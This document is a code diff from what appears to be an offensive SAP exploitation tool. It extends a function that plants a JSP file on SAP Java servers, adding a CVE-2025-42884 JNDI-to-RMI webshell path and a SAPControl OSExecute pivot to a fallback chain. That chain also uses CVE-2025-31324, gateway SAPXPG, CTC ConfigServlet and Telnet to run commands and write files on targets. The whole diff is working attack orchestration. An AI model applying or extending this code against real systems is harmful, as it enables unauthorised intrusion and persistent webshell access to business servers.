@@ -228,6 +228,8 @@ def deploy_logctl_jsp(node) -> str:
         _ctc_deploy_available, _telnet_deploy_available,
         _deploy_jsp_via_gw, _java_jsp_target_path,
         execute_cve_2025_31324_via_shell,
+        execute_cve_2025_42884_via_shell,
+        _cve_42884_available,
     )
     from sap_cve_2025_31324 import write_file_via_shell
     from sap_java_runner import _wait_for_jsp_ready
@@ -255,10 +257,37 @@ def deploy_logctl_jsp(node) -> str:
     jsp_url = f"http://{node.ip or node.hostname}:{http_port}/irj/{jsp_name}"
     jsp_bytes = LOGCTL_JSP.encode("utf-8")
 
-    _ctc_ok = _ctc_deploy_available(node)
-    _telnet_ok = (not _ctc_ok) and _telnet_deploy_available(node)
+    # Deploy-path priority (mirrors _ensure_java_db_jsp / extract_java_secstore):
+    #   CVE-31324 > GW SAPXPG > SAPControl OSExecute > CVE-2025-42884 > CTC > Telnet
+    # SAPControl OSExecute was a pre-existing gap: _deploy_jsp_via_gw already
+    # dispatches to SAPControl when node._cached_sapcontrol_pivot is cached,
+    # we just weren't offering that branch as an option.  CVE-2025-42884 is
+    # Windows-only (matches drop_cve_2025_42884_shell) and slots in before
+    # the admin-credential-dependent CTC/telnet paths — on a 42884-only
+    # Java-only box with no CTC and no telnet, 42884 is the ONLY option.
+    _sc_osexec_ok = bool(getattr(node, "_cached_sapcontrol_pivot", None))
+    _os_lc = (node.os_type or "").lower()
+    _os_windowsish = (not _os_lc) or ("windows" in _os_lc) or ("nt" in _os_lc)
+    _cve_42884_ok = (
+        (not node.cve_2025_31324_vulnerable)
+        and (not node.gw_vulnerable)
+        and (not _sc_osexec_ok)
+        and _cve_42884_available()
+        and bool(getattr(node, "cve_2025_42884_vulnerable", False))
+        and _os_windowsish)
+    _ctc_ok = ((not node.cve_2025_31324_vulnerable)
+               and (not node.gw_vulnerable)
+               and (not _sc_osexec_ok)
+               and _ctc_deploy_available(node))
+    _telnet_ok = ((not node.cve_2025_31324_vulnerable)
+                  and (not node.gw_vulnerable)
+                  and (not _sc_osexec_ok)
+                  and (not _ctc_ok)
+                  and _telnet_deploy_available(node))
     delivery = ("CVE-2025-31324" if node.cve_2025_31324_vulnerable
                 else "GW SAPXPG" if node.gw_vulnerable
+                else "SAPControl OSExecute" if _sc_osexec_ok
+                else "CVE-2025-42884 (JNDI→RMI webshell)" if _cve_42884_ok
                 else "CTC ConfigServlet" if _ctc_ok
                 else "Telnet" if _telnet_ok
                 else "NONE")
@@ -279,29 +308,66 @@ def deploy_logctl_jsp(node) -> str:
             print(f"[-] {node.sid}: logctl JSP write failed: "
                   f"{w.get('error')}")
             return ""
-    elif node.gw_vulnerable:
+    elif node.gw_vulnerable or _sc_osexec_ok:
+        # _deploy_jsp_via_gw → execute_os_command → picks GW SAPXPG when
+        # node.gw_vulnerable, else the SAPControl OSExecute pivot when
+        # node._cached_sapcontrol_pivot is cached.  One call, transport
+        # auto-selected one layer down.
         w = _deploy_jsp_via_gw(node, jsp_bytes, target_path,
                                label="logctl JSP")
         ok = w.get("success", False)
         if not ok:
-            print(f"[-] {node.sid}: logctl JSP GW write failed: "
+            _channel = "SAPControl OSExecute" if _sc_osexec_ok else "GW"
+            print(f"[-] {node.sid}: logctl JSP {_channel} write failed: "
                   f"{w.get('error', '?')}")
             return ""
-    elif _ctc_ok or _telnet_ok:
+    elif _cve_42884_ok or _ctc_ok or _telnet_ok:
+        # Java-native + post-RECON deploy paths, multi-method fall-through
+        # (same convention as PR #293 for _ensure_java_db_jsp).  42884
+        # first — unauth, no admin endpoint needed — then CTC, then
+        # Telnet for hardened targets that removed /ctc/ConfigServlet.
         r = None
-        if _ctc_ok:
+        attempted = []
+        if _cve_42884_ok:
+            attempted.append("CVE-42884")
+            execute_cve_2025_42884_via_shell(
+                node, "cmd.exe /C echo sapmap_prime")
+            if getattr(node, "cve_2025_31324_shells", None):
+                shell_url = node.cve_2025_31324_shells[-1]["url"]
+                w = write_file_via_shell(shell_url, target_path, jsp_bytes)
+                if w.get("success"):
+                    r = w
+                    print(f"[+] {node.sid}:   wrote "
+                          f"{w.get('chunks_written', 0)} chunk(s) via "
+                          f"CVE-42884 webshell")
+                else:
+                    print(f"[!] {node.sid}: CVE-42884 logctl JSP write "
+                          f"failed: {w.get('error')}")
+            else:
+                print(f"[!] {node.sid}: CVE-2025-42884 webshell "
+                      f"unavailable — trying post-RECON paths")
+        if (not r or not r.get("success")) and _ctc_ok:
+            attempted.append("CTC")
             r = _deploy_jsp_via_ctc(node, jsp_bytes, target_path,
                                     label="logctl JSP")
+            if not r.get("success"):
+                print(f"[!] {node.sid}: CTC deploy failed: "
+                      f"{r.get('error', '?')}")
+                r = None
         if (not r or not r.get("success")) and _telnet_deploy_available(node):
+            attempted.append("Telnet")
             r = _deploy_jsp_via_telnet(node, jsp_bytes, target_path,
                                       label="logctl JSP")
-        ok = r and r.get("success", False)
+        ok = bool(r and r.get("success"))
         if not ok:
-            print(f"[-] {node.sid}: logctl JSP deploy failed: "
-                  f"{(r or {}).get('error', '?')}")
+            err = (r or {}).get("error", "deploy failed")
+            print(f"[-] {node.sid}: logctl JSP deploy failed "
+                  f"({'/'.join(attempted) or 'none tried'}): {err}")
             return ""
     else:
-        print(f"[-] {node.sid}: no deployment path for logctl JSP")
+        print(f"[-] {node.sid}: no deployment path for logctl JSP "
+              f"(need CVE-2025-31324, CVE-2025-42884, GW vuln, "
+              f"SAPControl OSExecute pivot, or UME admin cred)")
         return ""
 
     if not _wait_for_jsp_ready(jsp_url, sid=node.sid, label="logctl JSP"):
